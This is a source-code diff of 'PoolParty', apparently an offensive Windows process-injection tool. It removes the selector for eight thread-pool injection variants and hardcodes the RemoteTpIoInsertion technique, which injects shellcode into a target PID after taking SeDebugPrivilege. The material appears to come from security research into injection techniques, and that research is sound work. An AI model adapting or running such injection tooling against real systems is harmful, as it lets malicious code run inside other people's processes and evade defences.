@@ -23,25 +23,18 @@ auto g_szShellcodeSize = sizeof(g_Shellcode);
 
 void PrintUsage()
 {
-	std::cout << "usage: PoolParty.exe -V <VARIANT ID> -P <TARGET PID>" << std::endl << std::endl <<
-		"VARIANTS:" << std::endl <<
+	std::cout << "usage: PoolParty.exe -P <TARGET PID> [-D]" << std::endl << std::endl <<
+		"VARIANT:" << std::endl <<
 		"------" << std::endl << std::endl <<
-		"#1: (WorkerFactoryStartRoutineOverwrite) " << std::endl << "\t+ Overwrite the start routine of the target worker factory" << std::endl << std::endl <<
-		"#2: (RemoteTpWorkInsertion) " << std::endl << "\t+ Insert TP_WORK work item to the target process's thread pool" << std::endl << std::endl <<
-		"#3: (RemoteTpWaitInsertion) " << std::endl << "\t+ Insert TP_WAIT work item to the target process's thread pool" << std::endl << std::endl <<
-		"#4: (RemoteTpIoInsertion) " << std::endl << "\t+ Insert TP_IO work item to the target process's thread pool" << std::endl << std::endl <<
-		"#5: (RemoteTpAlpcInsertion) " << std::endl << "\t+ Insert TP_ALPC work item to the target process's thread pool" << std::endl << std::endl <<
-		"#6: (RemoteTpJobInsertion) " << std::endl << "\t+ Insert TP_JOB work item to the target process's thread pool" << std::endl << std::endl << std::endl <<
-		"#7: (RemoteTpDirectInsertion) " << std::endl << "\t+ Insert TP_DIRECT work item to the target process's thread pool" << std::endl << std::endl << std::endl <<
-		"#8: (RemoteTpTimerInsertion) " << std::endl << "\t+ Insert TP_TIMER work item to the target process's thread pool" << std::endl << std::endl << std::endl <<
+		"(RemoteTpIoInsertion) " << std::endl << "\t+ Insert TP_IO work item to the target process's thread pool" << std::endl << std::endl <<
 		"EXAMPLES:" << std::endl <<
 		"------" << std::endl << std::endl <<
-		"#1 RemoteTpWorkInsertion against pid 1234 " << std::endl << "\t>>PoolParty.exe -V 2 -P 1234" << std::endl << std::endl <<
-		"#2 RemoteTpIoInsertion against pid 1234 with debug privileges" << std::endl << "\t>>PoolParty.exe -V 4 -P 1234 -D" << std::endl << std::endl;
+		"RemoteTpIoInsertion against pid 1234 " << std::endl << "\t>>PoolParty.exe -P 1234" << std::endl << std::endl <<
+		"RemoteTpIoInsertion against pid 1234 with debug privileges" << std::endl << "\t>>PoolParty.exe -P 1234 -D" << std::endl << std::endl;
 }
 
 POOL_PARTY_CMD_ARGS ParseArgs(int argc, char** argv) {
-	if (argc < 5) {
+	if (argc < 3) {
 		PrintUsage();
 		throw std::runtime_error("Too few arguments supplied ");
 	}
@@ -53,11 +46,6 @@ POOL_PARTY_CMD_ARGS ParseArgs(int argc, char** argv) {
 	{
 		auto CmdArg = args.at(i);
 
-		if (CmdArg == "-V" || CmdArg == "--variant-id")
-		{
-			CmdArgs.VariantId = stoi(args.at(++i));
-			continue;
-		}
 		if (CmdArg == "-P" || CmdArg == "--target-pid") 
 		{
 			CmdArgs.TargetPid = stoi(args.at(++i));
@@ -73,32 +61,6 @@ POOL_PARTY_CMD_ARGS ParseArgs(int argc, char** argv) {
 	}
 
 	return CmdArgs;
-}
-
-std::unique_ptr<PoolParty> PoolPartyFactory(int VariantId, int TargetPid)
-{
-	switch (VariantId)
-	{
-	case 1: 
-		return std::make_unique<WorkerFactoryStartRoutineOverwrite>(TargetPid, g_Shellcode, g_szShellcodeSize);
-	case 2:
-		return std::make_unique<RemoteTpWorkInsertion>(TargetPid, g_Shellcode, g_szShellcodeSize);
-	case 3:
-		return std::make_unique<RemoteTpWaitInsertion>(TargetPid, g_Shellcode, g_szShellcodeSize);
-	case 4:
-		return std::make_unique<RemoteTpIoInsertion>(TargetPid, g_Shellcode, g_szShellcodeSize);
-	case 5:
-		return std::make_unique<RemoteTpAlpcInsertion>(TargetPid, g_Shellcode, g_szShellcodeSize);
-	case 6:
-		return std::make_unique<RemoteTpJobInsertion>(TargetPid, g_Shellcode, g_szShellcodeSize);
-	case 7:
-		return std::make_unique<RemoteTpDirectInsertion>(TargetPid, g_Shellcode, g_szShellcodeSize);
-	case 8:
-		return std::make_unique<RemoteTpTimerInsertion>(TargetPid, g_Shellcode, g_szShellcodeSize);
-	default:
-		PrintUsage();
-		throw std::runtime_error("Invalid variant ID");
-	}
 }
 
 void InitLogging() 
@@ -131,7 +93,7 @@ int main(int argc, char** argv)
 			BOOST_LOG_TRIVIAL(info) << "Retrieved SeDebugPrivilege successfully";
 		}
 
-		const auto Injector = PoolPartyFactory(CmdArgs.VariantId, CmdArgs.TargetPid);
+		const auto Injector = std::make_unique<RemoteTpIoInsertion>(CmdArgs.TargetPid, g_Shellcode, g_szShellcodeSize);
 		Injector->Inject();
 	}
 	catch (const std::exception& ex) 
